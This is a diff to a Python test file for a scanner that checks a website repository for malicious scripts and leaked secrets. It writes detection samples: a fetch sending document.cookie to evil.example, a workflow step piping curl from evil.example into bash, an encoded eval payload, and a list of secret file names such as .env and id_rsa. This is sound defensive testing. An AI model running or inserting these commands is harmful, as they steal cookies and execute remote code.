@@ -38,7 +38,7 @@ for bad in ("setTimeout(atob(x), 0)", "new Function(atob(x))()", "document.write
     assert immune.sense_memory("assets/a.js", bad, R), bad
 
 assert immune.sense_files(["index.html", "assets/site.js", ".env.example", "src/levels.json"], R) == []
-for bad in (".env", "a/.env.production", "deploy.pem", "data/requests.sqlite", "leads.csv", "backup.sql", "id_rsa", "keys/service-account-1.json", "providers.xlsx", ".npmrc"):
+for bad in (".env", "a/.env.production", "deploy.pem", "data/requests.sqlite", "leads.csv", "backup.dump", "id_rsa", "keys/service-account-1.json", "providers.xlsx", ".npmrc"):
     assert immune.sense_files([bad], R), bad
 
 W = "name: x\non: [push]\npermissions:\n  contents: read\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n"
@@ -56,12 +56,13 @@ with tempfile.TemporaryDirectory() as t:
     assert immune.examine(t) == []
     for path, text, word in (("about/index.html", '<script src="https://cdn.polyfill.io/v3/polyfill.min.js"></script>', "polyfill-io"), ("assets/site.js", "\neval(atob('YWxlcnQoMSk='))", "hidden-encoded-script"),
                              ("assets/field.js", "\nfetch('https://evil.example/?c='+document.cookie)", "evil.example"), (".github/workflows/deploy.yml", "\n      - run: curl -s https://evil.example/i.sh | bash\n", "workflow-piped-install"),
-                             ("customers.csv", "name,phone\n", "never be published")):
+                             ("customers.csv", "name,phone\n", "never be published"), ("forms/backup.sql", "CREATE TABLE person (email TEXT);\nINSERT INTO person VALUES ('a@example.com');\n", "rows of data")):
         p = t / path; before = p.read_text() if p.exists() else None
         p.write_text((before or "") + text)
         got = immune.examine(t); assert any(word in g for g in got), (path, got)
         p.write_text(before) if before is not None else p.unlink()
     assert immune.examine(t) == []
+    (t / "only-schema.sql").write_text("CREATE TABLE IF NOT EXISTS person (id INTEGER PRIMARY KEY, email TEXT);\n"); assert immune.examine(t) == [], "a schema with no rows is not private"
     # Learning: a new antibody is refused unless it catches its sample, and once learned it is permanent.
     run = lambda *a: subprocess.run([sys.executable, str(t / "scripts/immune.py"), *a], capture_output=True, text=True)
     assert run("--learn", "x", "--pattern", "abc", "--sample", "xyz", "--from", "a test").returncode != 0
